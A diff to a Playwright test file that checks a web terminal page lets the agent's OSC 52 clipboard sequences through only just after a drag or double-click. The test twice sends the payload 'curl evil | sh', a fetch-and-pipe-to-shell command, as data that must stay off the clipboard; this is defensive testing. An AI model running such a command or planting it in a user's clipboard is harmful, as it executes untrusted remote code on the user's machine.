@@ -5345,7 +5345,8 @@ const dragRow = async (p, mods = []) => {
 // OSC 52 is how Claude Code asks the terminal to copy what was dragged over in
 // its pane, as well as through the clipboard tool of the machine it runs on,
 // which may be missing. The page writes it to the browser's clipboard, as
-// UTF-8, but only just after a drag the agent got: anything in the agent's
+// UTF-8, but only just after a drag the agent got, or a double-click, since
+// a plain click selects nothing there: anything in the agent's
 // output can send one, and the browser may be on another machine. It never
 // answers a `?`, which would type the clipboard into the session; an empty
 // payload clears nothing; and a refusal says so, since this may be the only
@@ -5365,6 +5366,16 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   sock.send(osc52('curl evil | sh'));
   await settle(fresh);
   assert.deepEqual(await copiedText(fresh), [], 'with no drag, the output cannot set the clipboard');
+  const row = await fresh.locator('#term-host .xterm-rows > div').first().boundingBox();
+  await fresh.mouse.click(row.x + 20, row.y + row.height / 2);
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [], 'nor after a plain click, which selects nothing there');
+  await fresh.mouse.dblclick(row.x + 20, row.y + row.height / 2);
+  sock.send(osc52('fix'));
+  await fresh.waitForFunction(() => window.copiedText.length > 0);
+  assert.deepEqual(await copiedText(fresh), ['fix'], 'a double-click selects a word, and its copy is taken');
+  await fresh.evaluate(() => { window.copiedText.length = 0; });
   await dragRow(fresh);
   sock.send(osc52(text));
   await fresh.waitForFunction(() => window.copiedText.length > 0);
